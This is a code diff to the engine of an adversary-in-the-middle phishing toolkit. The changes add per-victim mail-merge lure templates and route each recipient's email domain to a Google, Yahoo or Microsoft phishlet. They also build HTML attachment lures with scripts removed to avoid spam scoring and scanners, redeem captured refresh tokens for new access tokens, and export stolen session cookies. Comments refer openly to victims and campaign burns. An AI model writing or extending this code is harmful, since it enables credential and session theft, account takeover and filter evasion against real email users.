@@ -25,7 +25,10 @@ const { sendTelegram } = require('./notify');
 // render the account picker, whose tile POST is the one that dies with
 // "contextID ... matching cookie". Past this age the replay is pointed at the
 // sign-in landing instead, so the operator finishes with the emailed code.
-const STALE_REPLAY_MS = 30 * 60 * 1000;
+// Past this age a consumer capture is treated as stale and its MSA session
+// cookie is dropped (see buildLiveContext). Overridable so a replay can be
+// exercised against an older capture without waiting for a fresh victim.
+const STALE_REPLAY_MS = Number(process.env.SABLE_STALE_REPLAY_MS || process.env.AITM_STALE_REPLAY_MS) || 30 * 60 * 1000;
 
 // Generic Cloudflare API call, used only for gateway DNS. Throws on any non-2xx
 // so the caller can surface the reason (a 403 means the token lacks the scope).
@@ -100,6 +103,47 @@ function fillFields(html, vars) {
   });
 }
 
+// Mail-merge style tags for an outreach template. Same idea as a lead-list mail
+// merge, deliberately a different syntax from `{{slot|default}}` so an operator
+// cannot confuse a fixed word with a per-recipient value.
+const MERGE_RE = /##(EMAIL|B64EMAIL|NAME)##/g;
+
+function mergeValues(email) {
+  const addr = String(email || '').trim();
+  if (!addr) return { EMAIL: '', B64EMAIL: '', NAME: '' };
+  const local = addr.split('@')[0] || '';
+  const name = local.replace(/[._-]+/g, ' ').replace(/\d+/g, ' ').trim()
+    .split(/\s+/).filter(Boolean).slice(0, 2)
+    .map((w) => w[0].toUpperCase() + w.slice(1)).join(' ');
+  return {
+    EMAIL: addr,
+    B64EMAIL: Buffer.from(addr, 'utf8').toString('base64'),
+    NAME: name || local
+  };
+}
+
+function applyMergeTags(html, email) {
+  const v = mergeValues(email);
+  return String(html || '').replace(MERGE_RE, (_m, tag) => escapeText(v[tag] || ''));
+}
+
+// Consumer address -> phishlet, so one mailed link can serve every provider
+// instead of the operator picking a campaign per list.
+const PROVIDER_BY_DOMAIN = {
+  'gmail.com': 'google', 'googlemail.com': 'google',
+  'yahoo.com': 'yahoo', 'ymail.com': 'yahoo', 'rocketmail.com': 'yahoo',
+  'aol.com': 'yahoo', 'aim.com': 'yahoo', 'verizon.net': 'yahoo',
+  'att.net': 'yahoo', 'sbcglobal.net': 'yahoo', 'bellsouth.net': 'yahoo',
+  'outlook.com': 'microsoft-personal', 'hotmail.com': 'microsoft-personal',
+  'live.com': 'microsoft-personal', 'msn.com': 'microsoft-personal'
+};
+
+function providerForAddress(email) {
+  const domain = String(email || '').trim().toLowerCase().split('@')[1] || '';
+  return PROVIDER_BY_DOMAIN[domain] || 'microsoft';
+}
+
+
 // Known wording the shipped invoice pages actually use, so an existing gateway
 // can be made editable in one click instead of by hand. Only the first
 // occurrence of each literal is converted, and only when the slot is absent.
@@ -160,8 +204,9 @@ const { AcmeManager, STAGING, PRODUCTION } = require('./certs/acme');
 const { CloudflareDnsHook } = require('./certs/cloudflare');
 const { Setup, validateDomain, validatePorts, checkDns } = require('./setup');
 const {
-  buildJsonExport, buildCookiesTxt, buildCurl, LiveSessionStore
+  buildJsonExport, buildCookiesTxt, buildJarJs, buildCurl, LiveSessionStore
 } = require('./export');
+const { exchange: exchangeRefreshToken } = require('./token-exchange');
 
 class Engine extends EventEmitter {
   constructor(options = {}) {
@@ -201,6 +246,8 @@ class Engine extends EventEmitter {
     // Sessions this operator has already replayed via the live injector. Drives
     // the dashboard's "NEW" tag: a session that has not been replayed yet.
     this.replayedSessions = new Set();
+    // Injected in tests so the token exchange never leaves the box.
+    this.tokenFetch = options.tokenFetch || null;
     // How long new visitors stay decoyed after a burn before it is safe to
     // rotate. Overridable for a fast local burn.
     this.burnDrainMs = Number(options.burnDrainMs || process.env.SABLE_BURN_DRAIN_MS) || 5 * 60 * 1000;
@@ -314,12 +361,13 @@ class Engine extends EventEmitter {
       burnState: () => this.burnMeta(),
       pauseState: () => this._paused,
       gatewayFor: (host) => this.gatewayForHost(host),
-      gatewayRender: (gw) => this.gatewayRender(gw),
+      gatewayRender: (gw, opts) => this.gatewayRender(gw, opts),
       docViewer: this.docViewer,
       docLanding: this.docLanding,
       docFor: this.docFor,
       docScript: (id) => this.docScript(id),
       gatewayDocument: (id, opts) => this.gatewayDocument(id, opts),
+      gatewayAttachment: (id, opts) => this.gatewayAttachment(id, opts),
       // Replay-only cookie resync: keep the operator's tab topped up from the
       // current jar instead of making them re-copy a link when ESTSAUTH lapses.
       resyncMs: this.resyncMs,
@@ -768,6 +816,29 @@ class Engine extends EventEmitter {
     };
   }
 
+  // Redeem the newest captured refresh token for a fresh access token. A
+  // rotated token is stored as a new capture, so a session keeps working after
+  // the first call instead of burning the only token we had.
+  async tokenFromRefresh(id, opts = {}) {
+    const session = this.db.getSession(id);
+    if (!session) throw new Error(`unknown session: ${id}`);
+    const captured = (session.captures || [])
+      .filter((c) => /refresh/i.test(String(c.name || '')))
+      .sort((a, b) => (b.at || 0) - (a.at || 0))[0];
+    if (!captured) throw new Error('no refresh token captured for this session');
+    const result = await exchangeRefreshToken(captured.value, {
+      tenant: opts.tenant,
+      ...(this.tokenFetch ? { fetchImpl: this.tokenFetch } : {})
+    });
+    if (result.refreshToken && result.refreshToken !== captured.value) {
+      this.db.addCapture({
+        sessionId: id, kind: 'session', name: 'refresh_token',
+        value: result.refreshToken, method: 'token', channel: 'exchange'
+      });
+    }
+    return { ...result, capturedAt: captured.at || null };
+  }
+
   exportSession(id, format) {
     const session = this.db.getSession(id);
     if (!session) throw new Error(`unknown session: ${id}`);
@@ -784,6 +855,9 @@ class Engine extends EventEmitter {
 
     if (format === 'cookies.txt') {
       return { format, filename: `session-${id.slice(0, 8)}-cookies.txt`, content: buildCookiesTxt(cookies, id) };
+    }
+    if (format === 'jar.js') {
+      return { format, filename: `session-${id.slice(0, 8)}-cookies.js`, content: buildJarJs(cookies, id) };
     }
     if (format === 'curl') {
       return {
@@ -1240,14 +1314,14 @@ class Engine extends EventEmitter {
 
   listGateways() {
     return this.db.listGateways().map((g) => ({
-      id: g.id, name: g.name, host: g.host, destMode: g.dest_mode, destUrl: g.dest_url,
+      id: g.id, name: g.name, host: g.host, destMode: g.dest_mode, destUrl: g.dest_url, theme: g.theme, locale: g.locale, filename: g.filename,
       ttlMs: g.ttl_ms, active: !!g.active, reauth: !!g.reauth, html: g.html, hits: g.hits, createdAt: g.created_at,
       vars: parseVars(g.vars), fields: pageFields(g.html),
       url: this.gatewayPublicUrl(g)
     }));
   }
 
-  createGateway({ name, host, templateId, destMode = 'auto', destUrl = '', ttlMs = 0, html, reauth = true } = {}) {
+  createGateway({ name, host, templateId, destMode = 'auto', destUrl = '', ttlMs = 0, html, reauth = true, theme = '', locale = '', filename = '' } = {}) {
     host = String(host || '').trim().toLowerCase();
     if (!host || !/^[a-z0-9.-]+\.[a-z]{2,}$/.test(host)) throw new Error('a host like go.example.com is required');
     if (this.db.gatewayForHost(host) || this.db.listGateways().some((g) => g.host === host)) {
@@ -1262,7 +1336,10 @@ class Engine extends EventEmitter {
       destMode,
       destUrl,
       ttlMs,
-      reauth
+      reauth,
+      theme,
+      locale,
+      filename
     });
   }
 
@@ -1277,6 +1354,9 @@ class Engine extends EventEmitter {
     if (patch.ttlMs != null) next.ttl_ms = Math.max(0, Number(patch.ttlMs) || 0);
     if (patch.active != null) next.active = !!patch.active;
     if (patch.reauth != null) next.reauth = patch.reauth ? 1 : 0;
+    if (patch.theme != null) next.theme = String(patch.theme) || null;
+    if (patch.locale != null) next.locale = String(patch.locale) || null;
+    if (patch.filename != null) next.filename = String(patch.filename) || null;
     if (patch.vars != null || patch.html != null) {
       // Only keys the page actually has, trimmed; blanks fall back to the
       // default by being absent, so clearing a field restores the original.
@@ -1594,15 +1674,21 @@ class Engine extends EventEmitter {
   // Build the page for one visit. The destination is minted fresh here, so a
   // burn never invalidates mail that is already out: the token is created when
   // the victim clicks, not when the mail was sent.
-  gatewayPage(gw) {
+  gatewayPage(gw, opts = {}) {
     const ttl = Number(gw.ttl_ms) || 300000;
+    const email = String(opts.email || '').trim();
     let dest;
     if (gw.dest_mode === 'fixed' && gw.dest_url) {
-      dest = String(gw.dest_url);
+      dest = applyMergeTags(String(gw.dest_url), email);
     } else {
-      const primary = this.primaryHost('microsoft');
+      // Auto: route by the recipient's domain when the link carries one, so a
+      // single mailed template serves every provider. An unknown or missing
+      // address stays on the work/school phishlet.
+      const wanted = providerForAddress(email);
+      const phishlet = this.loader.get(wanted) ? wanted : 'microsoft';
+      const primary = this.primaryHost(phishlet);
       const port = this.httpsPort && Number(this.httpsPort) !== 443 ? `:${this.httpsPort}` : '';
-      const lure = this.createLure({ phishlet: 'microsoft', path: '/', label: `gw:${gw.name}`, ttlMs: ttl });
+      const lure = this.createLure({ phishlet, path: '/', label: `gw:${gw.name}`, ttlMs: ttl, email: email || '' });
       dest = `https://${primary}${port}/?l=${lure.token}`;
       // The post-auth viewer needs to know which gateway this victim came from.
       // Only the autocreated lure carries it; a fixed destination is left alone.
@@ -1612,6 +1698,8 @@ class Engine extends EventEmitter {
     const enc = Buffer.from(dest, 'utf8').toString('base64');
     const vars = parseVars(gw.vars);
     let html = fillFields(String(gw.html || BLANK_GATEWAY_HTML), vars);
+    html = applyMergeTags(html, email);
+    if (gw.locale) html = html.replace(/(<html[^>]*\blang=["'])[^"']*(["'])/i, `$1${escapeText(String(gw.locale).slice(0, 5))}$2`);
 
     // The template ships a literal `enc`; replace it so every config path agrees.
     html = html.replace(/("enc"\s*:\s*")[^"]*(")/, `$1${enc}$2`);
@@ -1812,10 +1900,47 @@ This page needs JavaScript. Continue at <a href="${dest.replace(/"/g, '&quot;')}
   }
 
   // Resolve a fixed destination that itself contains {{LURE}} into a real lure.
-  gatewayRender(gw) {
-    const page = this.gatewayPage(gw);
+  gatewayRender(gw, opts = {}) {
+    const page = this.gatewayPage(gw, opts);
     this.db.bumpGatewayHit(gw.id);
     return page;
+  }
+
+  // The attachment copy of a lure: the same page with every script and inline
+  // handler removed, and the CTA turned into a plain link.
+  //
+  // Mail-side JS is the difference that matters. A file opened from Outlook runs
+  // from the filesystem, so a <script> is both a spam-scoring signal and one more
+  // thing a scanner executes; the hand-off still has to work, which is what the
+  // anchor is for. Anything that only works in the hosted copy (the progress
+  // bar, the timer, the address prefill) is dropped on purpose.
+  gatewayAttachment(id, opts = {}) {
+    const gw = this.db.getGateway(id);
+    if (!gw) return null;
+    let { html } = this.gatewayPage(gw, opts);
+    const m = /window\.__LURE_DEST=("(?:[^"\\]|\\.)*")/.exec(html);
+    let href = '';
+    if (m) { try { href = JSON.parse(m[1]); } catch (err) { href = ''; } }
+
+    html = html
+      .replace(/<script\b[\s\S]*?<\/script>/gi, '')
+      .replace(/\son[a-z]+=("[^"]*"|'[^']*')/gi, '');
+
+    if (href) {
+      const anchor = (inner) => `<a href="${escapeText(href)}" style="display:inline-block;padding:11px 18px;`
+        + 'border-radius:8px;background:#0078d4;color:#fff;text-decoration:none;font-weight:600">'
+        + (inner || 'Open document') + '</a>';
+      const btn = /<button\b[^>]*>([\s\S]*?)<\/button>/i.exec(html);
+      if (btn) html = html.replace(btn[0], anchor(btn[1].trim()));
+      else html = html.replace(/<body(\s[^>]*)?>/i, (x) => x + anchor());
+    }
+
+    const mv = mergeValues(opts.email);
+    const base = String(gw.filename || gw.name || 'document')
+      .replace(MERGE_RE, (_m, tag) => mv[tag] || '')
+      .replace(/[^\w.\-]+/g, '-').replace(/-{2,}/g, '-').replace(/^[-.]+|[-.]+$/g, '').slice(0, 60) || 'document';
+    const filename = /\.html?$/i.test(base) ? base : `${base}.html`;
+    return { html, filename, dest: href };
   }
 
   // Resolve a phishlet's `live_target` (an ORIGIN url like
